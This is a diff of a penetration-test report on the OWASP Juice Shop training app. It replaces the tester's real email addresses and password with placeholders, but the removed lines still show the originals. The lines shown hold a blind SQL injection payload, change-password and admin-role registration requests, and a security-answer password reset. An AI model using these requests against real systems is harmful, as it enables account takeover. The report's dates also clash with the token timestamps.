@@ -7,7 +7,7 @@
 - **Report version:** v1.0 
 - **Test window:** 2025-12-01 to 2025-12-23
 - **Report date:** 12/23/2025
-- **Contact:** laney.aurora.wells@proton.me
+- **Contact:** ny.laney.aurora.wells@proton.me
 
 ---
 
@@ -15,7 +15,7 @@
 
 ### **1.1 Background**
 
-In October 2023, Shan Shan performed a simulated web application penetration test against the OWASP Juice Shop application. This assessment aimed to identify security vulnerabilities that could compromise customer data, allow unauthorized access, or disrupt business functionality in an e-commerce context. The testing followed industry-standard methodologies including the OWASP Testing Guide v4.2.
+In December 2025, Shan Shan performed a simulated web application penetration test against the OWASP Juice Shop application. This assessment aimed to identify security vulnerabilities that could compromise customer data, allow unauthorized access, or disrupt business functionality in an e-commerce context. The testing followed industry-standard methodologies including the OWASP Testing Guide v4.2.
 
 ## **2. Introduction**
 
@@ -74,8 +74,8 @@ Both **manual testing techniques** and **tool-assisted analysis** (e.g., int
 ### **1.5 Testing Timeline**
 The penetration testing activities were conducted during the following period:
 
-- **Start Date:** October 2023
-- **End Date:** October 2023
+- **Start Date:** 2025-12-01
+- **End Date:** 2025-12-23
 
 Testing was performed in a controlled environment to avoid unintended impact on external systems.
 
@@ -173,8 +173,8 @@ This confirms the presence of **Boolean-based Blind SQL Injection**.
 injected request body 2:
 ```
 {
-  "email": "zzshanshan@gmail.com' AND 2641=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2))))-- mftU",
-  "password": "33baobao"
+  "email": "testuser@example.com' AND 2641=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2))))-- mftU",
+  "password": "P@ssw0rd123!"
 }
 ```
 
@@ -307,7 +307,7 @@ Content-Type: application/json
 Request body:
 ```
 {
-  "email": "zzshanshan@gmail.com",
+  "email": "testuser@example.com",
   "password": "incorrect_password"
 }
 ```
@@ -385,8 +385,8 @@ Content-Type: application/json
 Request body:
 ```
 {
-  "email": "zzshanshan@gmail.com",
-  "password": "33baobao"
+  "email": "testuser@example.com",
+  "password": "P@ssw0rd123!"
 }
 ```
 
@@ -406,8 +406,8 @@ Decoding the JWT payload reveals the following user information, including the p
 {
   "data": {
     "id": 371,
-    "email": "zzshanshan@gmail.com",
-    "password": "d655a7cc2cfeca9a444a23a0a3412a11",
+    "email": "testuser@example.com",
+    "password": "5fe71ffb6aa465e11cee013955c28beb",
     "role": "customer",
     "createdAt": "2026-03-08 20:12:13.671 +00:00",
     "updatedAt": "2026-03-09 17:23:43.511 +00:00"
@@ -418,7 +418,7 @@ Decoding the JWT payload reveals the following user information, including the p
 Request 2:
 
 ```
-GET /rest/user/change-password?new=33baobao&repeat=33baobao  
+GET /rest/user/change-password?new=P@ssw0rd123!&repeat=P@ssw0rd123!  
 Authorization: Bearer <JWT_TOKEN>
 ```
 
@@ -428,7 +428,7 @@ Observed response:
   "user": {
     "id": 1,
     "email": "admin@juice-sh.op",
-    "password": "d655a7cc2cfeca9a444a23a0a3412a11",
+    "password": "5fe71ffb6aa465e11cee013955c28beb",
     "role": "admin"
   }
 }
@@ -496,7 +496,7 @@ Potential risks include:
 Request:
 
 ```
-GET /rest/user/change-password?new=33baobao&repeat=33baobao
+GET /rest/user/change-password?new=P@ssw0rd123!&repeat=P@ssw0rd123!
 Authorization: Bearer <JWT_TOKEN>
 ```
 
@@ -509,7 +509,7 @@ HTTP/1.1 200 OK
   "user": {
     "id": 1,
     "email": "admin@juice-sh.op",
-    "password": "d655a7cc2cfeca9a444a23a0a3412a11",
+    "password": "5fe71ffb6aa465e11cee013955c28beb",
     "role": "admin"
   }
 }
@@ -577,7 +577,7 @@ If these logs are accessible to administrators, third-party services, or attacke
 Request:
 
 ```
-GET /rest/user/change-password?new=33baobao&repeat=33baobao
+GET /rest/user/change-password?new=P@ssw0rd123!&repeat=P@ssw0rd123!
 Authorization: Bearer <JWT_TOKEN>
 ```
 
@@ -697,9 +697,9 @@ Host: 127.0.0.1:3000
 Content-Type: application/json
 
 {
-  "email":"cccshanshan@gmail.com",
-  "password":"33baobao",
-  "passwordRepeat":"33baobao",
+  "email":"testuser2@example.com",
+  "password":"P@ssw0rd123!",
+  "passwordRepeat":"P@ssw0rd123!",
   "securityQuestion":{
     "id":2,
     "question":"Mother's maiden name?",
@@ -718,7 +718,7 @@ HTTP/1.1 201 Created
 	"status":"success",  
 	"data":{  
 	"id":25,  
-	"email":"cccshanshan@gmail.com",  
+	"email":"testuser2@example.com",  
 	"role":"admin",  
 	"profileImage":"/assets/public/images/uploads/defaultAdmin.png",  
 	"isActive":true  
@@ -808,8 +808,8 @@ POST /api/Users/
 Content-Type: application/json
 
 {  
- "password":"33baobao",  
- "passwordRepeat":"33baobao",  
+ "password":"P@ssw0rd123!",  
+ "passwordRepeat":"P@ssw0rd123!",  
  "securityQuestion":{  
    "id":2,  
    "question":"Mother's maiden name?",  
@@ -1084,7 +1084,7 @@ The attacker can reuse the stolen token to perform authenticated API requests.
 Example request:
 
 ```
-GET /rest/user/change-password?new=33baobao&repeat=33baobao
+GET /rest/user/change-password?new=P@ssw0rd123!&repeat=P@ssw0rd123!
 Authorization: Bearer <JWT_TOKEN>
 ```
 
@@ -1095,7 +1095,7 @@ Observed response:
   "user": {
     "id": 1,
     "email": "admin@juice-sh.op",
-    "password": "d655a7cc2cfeca9a444a23a0a3412a11",
+    "password": "5fe71ffb6aa465e11cee013955c28beb",
     "role": "admin"
   }
 }
@@ -2654,8 +2654,8 @@ Content-Type: application/json
 {
   "email":"jim@juice-sh.op",
   "answer":"Samuel",
-  "new":"33baobao",
-  "repeat":"33baobao"
+  "new":"P@ssw0rd123!",
+  "repeat":"P@ssw0rd123!"
 }
 ```
 Observed response:
